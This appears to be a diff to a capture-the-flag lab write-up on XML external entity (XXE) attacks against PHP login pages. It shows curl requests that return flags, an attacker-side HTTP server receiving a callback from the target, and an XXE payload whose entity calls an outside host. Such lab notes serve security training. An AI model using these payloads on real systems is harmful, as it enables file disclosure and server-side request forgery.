@@ -140,3 +140,25 @@ You have logged in as user admin with password admin ETSCTF_1d560a80973f231715b0
 $ curl -s -d @lfi.xml http://10.0.1.1/1stGrade/
 You have logged in as user ETSCTF_fd591191e15642093f8f20c0a3fa5b03
  with password admin ETSCTF_4f919b4de0f18c6626d20f68972b6540[ble: EOF]     
+
+
+----------------------------------------------------------------
+# Then testing of rfi in 2nd Grading
+$ python3 -m http.server 8000
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+10.0.1.1 - - [22/Dec/2026 21:11:12] "GET / HTTP/1.0" 200 -
+
+$ curl -s -d @lfi.xml http://10.0.1.1/2ndGrade/
+<br />
+<b>Warning</b>:  DOMDocument::loadXML(): StartTag: invalid element name in http://10.10.0.5:8000, line: 1 in <b>/index.php</b> on line <b>21</b><br /
+....
+
+Payload:
+<?xml version="1.0"?>
+<!DOCTYPE test [
+    <!ENTITY xxe SYSTEM "http://10.10.0.5:8000">
+]>
+<creds>
+    <user>&xxe;</user>
+    <pass>admin</pass>
+</creds>
